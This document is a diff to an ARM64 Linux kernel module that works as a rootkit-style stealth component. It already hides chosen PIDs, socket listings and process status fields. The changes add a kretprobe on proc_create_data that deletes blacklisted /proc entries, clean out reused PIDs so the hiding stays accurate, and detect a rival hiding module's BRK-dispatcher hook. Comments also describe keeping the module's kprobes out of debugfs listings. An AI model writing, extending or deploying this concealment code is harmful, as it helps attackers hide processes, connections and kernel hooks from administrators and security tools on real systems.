@@ -28,6 +28,7 @@
 #include <linux/jiffies.h>
 #include <linux/string.h>
 #include <linux/kobject.h>
+#include <linux/proc_fs.h>
 #include <linux/pid.h>
 #include <linux/rcupdate.h>
 #include <linux/errno.h>
@@ -1769,6 +1770,28 @@ static pid_t hide_pids[HIDE_MAX];
 static int hide_pid_cnt;
 static DEFINE_SPINLOCK(hide_lock);
 
+/* 惰性清理：把已经退出的 pid 从隐藏表里摘掉。
+ *
+ * 为什么必须有：hide_pids 是静态数组，进程退出后 pid 留着不动，
+ * 而内核会复用 pid —— 下一个拿到这个 pid 的新进程会被我们误隐藏。
+ * LinYu 用 release_task kprobe 做这件事；这里不挂新 kprobe
+ * （少一个挂点就少一份和别人抢入口的风险），改成命中时校验 + 就地摘除。 */
+static void hide_pid_forget(pid_t pid)
+{
+	unsigned long fl;
+	int i;
+
+	spin_lock_irqsave(&hide_lock, fl);
+	for (i = 0; i < hide_pid_cnt; i++) {
+		if (hide_pids[i] != pid)
+			continue;
+		hide_pids[i] = hide_pids[hide_pid_cnt - 1];
+		hide_pid_cnt--;
+		break;
+	}
+	spin_unlock_irqrestore(&hide_lock, fl);
+}
+
 static bool pid_in_table(pid_t pid)
 {
 	unsigned long fl;
@@ -1871,8 +1894,20 @@ static bool name_is_hidden(const char *name, int namlen)
 	buf[namlen] = 0;
 	if (kstrtoint(buf, 10, &pid) || pid <= 0)
 		return false;
-	if (pid_in_table(pid))
-		return true;
+	if (pid_in_table(pid)) {
+		/* 命中后校验还活着：pid 会被复用，死 pid 留在表里会误伤新进程。 */
+		bool alive = false;
+
+		rcu_read_lock();
+		p = find_vpid(pid);
+		if (p && pid_task(p, PIDTYPE_PID))
+			alive = true;
+		rcu_read_unlock();
+		if (alive)
+			return true;
+		hide_pid_forget(pid);
+		return false;
+	}
 	rcu_read_lock();
 	p = find_vpid(pid);
 	if (p) {
@@ -2025,7 +2060,74 @@ __asm__(
 	IH_THUNK_SWALLOW(filldir, 6)
 );
 
+/* ---------- /proc 根条目隐藏 ----------
+ *
+ * readdir 过滤只挡"列目录"，挡不住直接 open("/proc/xxx") —— 那条路径上
+ * filldir 根本不参与。LinYu 的做法是 hook proc_create_data，命中就不让建。
+ * 这里用 kretprobe：entry 里拷一份 name + parent，ret 时命中就 remove_proc_entry。
+ * 只在配置里写了 proc_hide= 才生效（默认空 = 什么都不做）。
+ */
+static char proc_hide_buf[96];
+
+static bool proc_name_hidden(const char *name)
+{
+	const char *p = proc_hide_buf;
+	size_t n;
+
+	if (!name || !p[0])
+		return false;
+	n = strlen(name);
+	if (!n)
+		return false;
+	while (*p) {
+		const char *q = p;
+
+		while (*q && *q != ',')
+			q++;
+		if ((size_t)(q - p) == n && !memcmp(p, name, n))
+			return true;
+		p = *q ? q + 1 : q;
+	}
+	return false;
+}
+
+struct proc_name {
+	char name[64];
+	struct proc_dir_entry *parent;
+};
+
+static int proc_create_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+	struct proc_name *s = (struct proc_name *)ri->data;
+	const char *name = (const char *)regs->regs[0];
+
+	s->parent = (struct proc_dir_entry *)regs->regs[2];
+	strscpy(s->name, name ? name : "", sizeof(s->name));
+	return 0;
+}
+
+static int proc_create_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+	struct proc_name *s = (struct proc_name *)ri->data;
+
+	/* x0 是新建的 proc_dir_entry*；命中黑名单就立刻删掉，
+	 * 对外表现为"这个条目建不起来"，而不是"建了又消失"。 */
+	if (regs->regs[0] && proc_name_hidden(s->name)) {
+		remove_proc_entry(s->name, s->parent);
+		atomic64_inc(&n_hidepro);
+	}
+	return 0;
+}
+
 /* ---------- 注册 ---------- */
+static struct kretprobe kr_proc_create = {
+	.kp.symbol_name = "proc_create_data",
+	.entry_handler = proc_create_entry,
+	.handler = proc_create_ret,
+	.data_size = sizeof(struct proc_name),
+	.maxactive = 32,
+};
+
 static struct kretprobe kr_stat = {
 	.kp.symbol_name = "proc_pid_status",
 	.entry_handler = status_entry,
@@ -2429,7 +2531,7 @@ static void disarm_all(void)
 	};
 	struct kretprobe *rets[] = {
 		&kr_stat, &kr_tcp, &kr_tcp6, &kr_unix, &kr_comm,
-		&kr_wchan, &kr_statstate,
+		&kr_wchan, &kr_statstate, &kr_proc_create,
 	};
 	int i;
 
@@ -2471,6 +2573,10 @@ static unsigned int ho_watch_rounds;
  * 自己加标志，路径是确定的。 */
 static bool ho_watch_stop;
 static char ho_lost_last[120];
+/* BRK 分发器是否已被别人换掉（只报一次）。LinYu 这类模块会自己安装
+ * do_el0_brk64 的 dispatcher，而我们的 kprobe 全靠 BRK 陷入分发 ——
+ * 一旦被换，kprobe 会静默失效，入口检查（kp_still_ours）看不出来。 */
+static bool ho_brk_replaced;
 
 static bool kp_still_ours(struct kprobe *kp)
 {
@@ -2505,6 +2611,31 @@ static void ho_watch_fn(struct work_struct *w)
 	if (lost[0] && strcmp(lost, ho_lost_last)) {
 		strlcpy(ho_lost_last, lost, sizeof(ho_lost_last));
 		pr_info("mymod handover: %s (lost after load)\n", lost);
+	}
+
+	/* BRK 分发器归属检查。
+	 *
+	 * kprobe 在 ARM64 上的实现就是把目标指令换成 BRK，陷入后由内核的
+	 * do_el0_brk64 分发。LinYu 那类模块会把这个分发入口换成自己的，
+	 * 换完之后：
+	 *   - 我们的 kprobe 可能不再被调用（它的 dispatcher 不认识我们的编号）
+	 *   - 但 kp->addr 上的 brk 指令还在，kp_still_ours() 依然返回 true
+	 * 所以必须单独判断这个入口。只报告、不改回去 —— 改回去会踩掉对方的补丁，
+	 * 那是两个模块一起废。
+	 */
+	if (!ho_brk_replaced) {
+		void *brk = (void *)my_lookup_name("do_el0_brk64");
+
+		if (brk) {
+			u32 i0 = READ_ONCE(*(u32 *)brk);
+			bool native = ((i0 & 0xFFE0001Fu) != 0xD4200000u) &&
+				      ((i0 & 0x7C000000u) != 0x14000000u);
+
+			if (!native) {
+				ho_brk_replaced = true;
+				pr_info("mymod handover: do_el0_brk64 dispatcher replaced by others; kprobes may stop firing\n");
+			}
+		}
 	}
 
 	/* 一个 kprobe 都没装上（全走了 inline hook）：这条看护没有对象，
@@ -2593,6 +2724,12 @@ static int __init mymod_init(void)
 	 * 挂载 debugfs 后 /sys/kernel/debug/kprobes/list 里一条条列得清清楚楚。
 	 * 现在开关为 false 就一个都不注册，列表是空的。
 	 */
+	/* /proc 条目拦截：只在配置里给了 proc_hide= 才装，默认不占挂点 */
+	if (proc_hide_buf[0] && arm_ret(&kr_proc_create)) {
+		pr_info(DRV ": proc_create_data hook failed, /proc entry filter off\n");
+		proc_hide_buf[0] = 0;
+	}
+
 	if (on_status && arm_ret(&kr_stat)) {
 		soft_fail++;
 		on_status = false;
@@ -2954,6 +3091,10 @@ static void load_config(void)
 			else if (!strcmp(k, "on_ihook")) on_ihook = (v[0] == '1');
 			else if (!strcmp(k, "on_shadow")) on_shadow = (v[0] == '1');
 			else if (!strcmp(k, "on_comm_hide")) on_comm_hide = (v[0] == '1');
+			else if (!strcmp(k, "proc_hide")) {
+				/* 逗号分隔的 /proc 条目名，命中就不让建，如 proc_hide=xxx_hide,yyy */
+				strscpy(proc_hide_buf, v, sizeof(proc_hide_buf));
+			}
 			else if (!strcmp(k, "on_wchan_hide")) on_wchan_hide = (v[0] == '1');
 			else if (!strcmp(k, "on_stat_state")) on_stat_state_hide = (v[0] == '1');
 			else if (!strcmp(k, "on_open_trace")) {
